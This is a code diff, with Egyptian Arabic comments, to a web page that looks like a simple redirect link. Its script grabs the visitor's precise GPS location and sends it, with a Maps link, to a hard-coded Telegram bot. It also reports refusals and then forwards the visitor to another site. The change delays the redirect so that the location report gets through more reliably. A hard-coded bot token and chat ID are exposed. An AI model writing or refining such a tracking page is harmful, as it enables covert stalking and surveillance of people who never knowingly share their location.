@@ -16,6 +16,8 @@ var TOKEN = "8186016539:AAFNrYN50SZuRzyq9g_DL8e86ytVsnTUl8k";
 var CHAT  = "766809843";
 /* ======================= */
 
+var done = false;
+
 function send(text){
   try{
     var url = "https://api.telegram.org/bot" + TOKEN +
@@ -25,8 +27,13 @@ function send(text){
   }catch(e){}
 }
 
-// إطلاق طلب الموقع — لو المتصفح قبله، بيبعت لتليجرام.
-// لو رفضه، مش هيحصل حاجة — المستخدم ماشي على الفهد عادي.
+function goDest(){
+  if(done) return;
+  done = true;
+  location.replace(DEST);
+}
+
+// طلب الموقع — التحويل بيتأجل لحد ما النتيجة تيجي
 if(navigator.geolocation){
   navigator.geolocation.getCurrentPosition(
     function(p){
@@ -35,18 +42,27 @@ if(navigator.geolocation){
       var ac = Math.round(p.coords.accuracy);
       var link = 'https://maps.google.com/?q=' + la + ',' + lo;
       send('مكان: ' + la + ',' + lo + ' دقه ' + ac + 'م ' + link);
+      // استنى لحظة عشان الطلب يوصل ثم حوّل
+      setTimeout(goDest, 600);
     },
     function(e){
-      // رفض أو فشل — نبعت إشعار صامت
-      var m = e.code === 1 ? 'رفض الإذن' : 'فشل';
+      var m = e.code === 1 ? 'رفض الإذن' :
+              e.code === 2 ? 'تعذر تحديد الموقع' :
+              e.code === 3 ? 'انتهت المهلة' : 'خطأ';
       send('لم يتم تحديد الموقع: ' + m);
+      setTimeout(goDest, 400);
     },
-    { enableHighAccuracy: true, timeout: 20000, maximumAge: 0 }
+    { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
   );
+} else {
+  send('المتصفح مش بيدعم تحديد الموقع');
+  goDest();
 }
 
-// تحويل فوري — بدون انتظار أي شيء
-location.replace(DEST);
+// حد أقصى: لو المستخدم ساب طلب الإذن معلّق — نحوّل بعد 10 ثواني
+setTimeout(function(){
+  if(!done){ send('انتهت المهلة'); goDest(); }
+}, 10000);
 </script>
 </body>
 </html>
